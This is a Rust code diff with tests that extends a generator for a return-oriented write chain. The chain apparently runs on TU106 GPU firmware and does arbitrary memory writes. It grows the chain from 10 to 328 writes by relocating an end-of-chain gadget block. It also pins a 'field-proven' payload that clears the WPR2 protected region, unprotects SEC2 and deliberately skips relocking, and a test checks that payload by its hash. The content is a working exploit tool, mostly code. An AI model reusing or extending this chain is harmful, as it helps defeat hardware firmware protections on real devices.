@@ -647,6 +647,41 @@ pub const CMP50_SECONDARY_SLOTS: [(u32, u32); 10] = [
     (0x00BCCC, 0x00BCE8),
 ];
 
+/// One secondary-stack walk pitch (0x30 bytes), offsets relative to the
+/// unit's value slot. Every word is dual-purpose: the [+0x00/+0x04/+0x08]
+/// triple also serves as the previous unit's write-frame cargo/pad/pc
+/// slots - the walk reads the same words in two roles (replay-decoded
+/// grammar, pivot-attempts README). [+0x10..+0x18] are the addr-frame pop
+/// slots, [+0x28/+0x2C] the write-frame r2/r1 slots.
+pub const CMP50_UNIT_TEMPLATE: [(u32, u32); 12] = [
+    (0x00, 0), // VALUE (patched per write)
+    (0x04, 0xCBD), // value-frame pad / token-loop filler
+    (0x08, 0x10AA), // write-frame pc (0x10AA writer)
+    (0x0C, 0xCBD), // write-tail pc -> token loop
+    (0x10, 0),
+    (0x14, 0),
+    (0x18, 0),
+    (0x1C, 0), // ADDR (patched per write)
+    (0x20, 0xCBD),
+    (0x24, 0x1F89), // addr-frame pc -> form-args
+    (0x28, 0), // write-frame r2 slot
+    (0x2C, 0), // write-frame r1 slot
+];
+/// First extended pitch (V11 = V10 + 0x30); pitches continue every 0x30.
+/// NOT 0xBD00: the stock layout's last pitch ends at V10+0x34, and the
+/// end-of-chain block only starts at V10+0x30 - the off-by-4 phase shift
+/// was the >10 splice failure mode (pc took a value word).
+pub const CMP50_PITCH_V11: u32 = 0xBCFC;
+/// The stock end-of-chain block [start, end): last write-frame r0slot/pad/
+/// pc (V10+0x30/+0x34/+0x38), the 0x5FF pop7 tail-pc word, the pop7 frame,
+/// the 0xD27 bootstrap pc into the booter's real epilogue and the park
+/// words. Moved wholesale when the chain extends past the 10 stock slots.
+pub const CMP50_END_BLOCK: (u32, u32) = (0xBCFC, 0xBD70);
+/// Secondary-chain capacity: pitches V11..V_N with the moved end block
+/// still clear of the primary window at 0xF910: V_N + 0x30 + 0x74 <=
+/// 0xF910 => 0x30*(N-11) <= 0x3B70 => N <= 328.
+pub const CMP50_MAX_WRITES: usize = 328;
+
 /// The CMP50 architecture with a parameterized secondary write chain: the
 /// golden prologue/window verbatim (FEAT PLM open + SS0 arm fixed as the
 /// unlock prefix), the user's (addr, value) writes in the 10 field-proven
@@ -654,23 +689,79 @@ pub const CMP50_SECONDARY_SLOTS: [(u32, u32); 10] = [
 /// cleanup tail verbatim. The WPR2 HI-clear + LO-restore-cold pair is
 /// slot-native here - directly relevant to the TU11x handoff question
 /// (#246/#280).
+///
+/// Chains beyond the 10 stock slots continue on the replay-decoded pitch
+/// grid (0x30 units from V11 = 0xBCFC) with the end-of-chain block
+/// relocated below the primary window; the interp chain-replay verifies
+/// the splice end-to-end (write order + cleanup + park identical to the
+/// golden walk). Byte-identical to the field-proven layout for <=10.
 pub fn synth_cmp50_writes(writes: &[(u32, u32)]) -> Vec<u8> {
     assert!(
-        writes.len() <= CMP50_SECONDARY_SLOTS.len(),
-        "cmp50 secondary capacity is {} writes (the field-proven layout)",
-        CMP50_SECONDARY_SLOTS.len()
+        writes.len() <= CMP50_MAX_WRITES,
+        "cmp50 secondary capacity is {} writes (10 stock slots + extended pitches below the 0xF910 window)",
+        CMP50_MAX_WRITES
     );
     let mut p = synth_cmp50();
     let noop: (u32, u32) = (0x0000_1480, 0x0000_0CBD);
+    let mut word = |p: &mut Vec<u8>, off: u32, v: u32| {
+        let o = off as usize;
+        assert!(o + 4 <= V67_SIZE, "cmp50 word {off:#x} outside the image");
+        p[o..o + 4].copy_from_slice(&v.to_le_bytes());
+    };
     for (i, slot) in CMP50_SECONDARY_SLOTS.iter().enumerate() {
         let (addr, value) = writes.get(i).copied().unwrap_or(noop);
         for (off, v) in [(slot.0, value), (slot.1, addr)] {
-            let o = off as usize;
-            assert!(o + 4 <= V67_SIZE);
-            p[o..o + 4].copy_from_slice(&v.to_le_bytes());
+            word(&mut p, off, v);
+        }
+    }
+    if writes.len() <= CMP50_SECONDARY_SLOTS.len() {
+        return p;
+    }
+    // Extend: move the end-of-chain block up first (copy_within is a
+    // memmove - the range overlaps for small deltas), then lay the pitch
+    // templates over the vacated span. The last pitch abuts the moved
+    // block exactly (its write-frame cargo/pad/pc are the block's first
+    // three words).
+    let n = writes.len() as u32;
+    let delta = 0x30 * (n - 10);
+    let (b0, b1) = (CMP50_END_BLOCK.0 as usize, CMP50_END_BLOCK.1 as usize);
+    p.copy_within(b0..b1, b0 + delta as usize);
+    for k in 11..=n {
+        let v = CMP50_PITCH_V11 + 0x30 * (k - 11);
+        let (addr, value) = writes[(k - 1) as usize];
+        for (off, tv) in CMP50_UNIT_TEMPLATE {
+            let wv = match off {
+                0x00 => value,
+                0x1C => addr,
+                _ => tv,
+            };
+            word(&mut p, v + off, wv);
         }
     }
     p
+}
+
+/// The field-proven 10-write no-close chain (the attempt7/8 H: payload,
+/// sha256 2036fd08...): SS1 arm, WPR2 HI clear + LO restore to the stock
+/// cold value, SEC2 unprotect x2, five SW_SCRATCH depth markers
+/// (0xC0DE0001-5 @0x1488-0x1498) - and deliberately NO FEAT relock tail:
+/// the door-open form both driver stacks accepted on the TU106 bench.
+/// The FEAT PLM open + SS0 arm ride in the fixed window prefix.
+pub const CMP50_TENW_NOCLOSE: [(u32, u32); 10] = [
+    (0x40966C, 0x0000_0008),
+    (0x1FA828, 0x0000_0000),
+    (0x1FA824, 0x1FFF_FE00),
+    (0x8403C4, 0x0000_00FF),
+    (0x8403C4, 0x0000_00FF),
+    (0x001488, 0xC0DE_0001),
+    (0x00148C, 0xC0DE_0002),
+    (0x001490, 0xC0DE_0003),
+    (0x001494, 0xC0DE_0004),
+    (0x001498, 0xC0DE_0005),
+];
+
+pub fn synth_cmp50_10w_noclose() -> Vec<u8> {
+    synth_cmp50_writes(&CMP50_TENW_NOCLOSE)
 }
 
 /// The CMP50 ZERO-SS variant (the Step-1 placement isolator for the
@@ -996,10 +1087,49 @@ mod tests {
     }
 
     #[test]
-    #[should_panic(expected = "capacity is 10")]
-    fn cmp50_rejects_more_than_ten_secondary_writes() {
-        let writes = vec![(0x1480u32, 0u32); 11];
+    fn cmp50_accepts_an_eleven_write_chain_on_the_pitch_grid() {
+        // the >10 splice: pitch V11 lands at V10+0x30 = 0xBCFC (NOT 0xBD00 -
+        // the off-by-4 phase shift was the first splice failure mode: the pc
+        // consumed the value word), the end-of-chain block moves +0x30, and
+        // W10's entry pc (0x10AA @0xBD04) survives as pitch V11's [+0x08].
+        let writes = vec![(0x1480u32, 0u32); 11]; // (addr=0x1480, value=0)
+        let p = synth_cmp50_writes(&writes);
+        assert_eq!(p.len(), V67_SIZE);
+        let word = |off: usize| -> u32 {
+            u32::from_le_bytes(p[off..off + 4].try_into().unwrap())
+        };
+        // pitch V11 at 0xBCFC: value/addr slots carry write #11 (the no-op)
+        assert_eq!(word(0xBCFC), 0);
+        assert_eq!(word(0xBD18), 0x1480);
+        // the template's structural words
+        assert_eq!(word(0xBD04), 0x10AA); // W10 entry pc (dual-role [+0x08])
+        assert_eq!(word(0xBD20), 0x1F89); // addr-frame pc
+        // the end-of-chain block moved +0x30: pop7 frame regs + bootstrap
+        assert_eq!(word(0xBD38), 0x5FF); // tail-pc word (was 0xBD08)
+        assert_eq!(word(0xBD48), 0x8E18); // pop7 r3 slot (was 0xBD18)
+        assert_eq!(word(0xBD5C), 0xD27); // bootstrap pc (was 0xBD2C)
+        assert_eq!(word(0xBD9C), 0x7C43); // park gadget (was 0xBD6C)
+    }
+
+    #[test]
+    #[should_panic(expected = "capacity is 328")]
+    fn cmp50_rejects_chains_past_the_window_bound() {
+        let writes = vec![(0x1480u32, 0u32); CMP50_MAX_WRITES + 1];
         let _ = synth_cmp50_writes(&writes);
+    }
+
+    #[test]
+    fn cmp50_10w_noclose_reproduces_the_field_artifact() {
+        // sha256 2036fd08... = the H: payload that passed BOTH driver stacks
+        // on the TU106 bench (attempt7 GSP-ON, attempt8 legacy GSP-OFF,
+        // docs/evidence/tu106-1f07/pivot-attempts/) - the no-close form,
+        // pinned as a generator golden.
+        let p = synth_cmp50_10w_noclose();
+        assert_eq!(p.len(), V67_SIZE);
+        assert_eq!(
+            sha256_hex(&p),
+            "2036fd081317de844db041607a63a7ee79cf8a1acad1039d74a90a42e57e5421"
+        );
     }
 
     #[test]
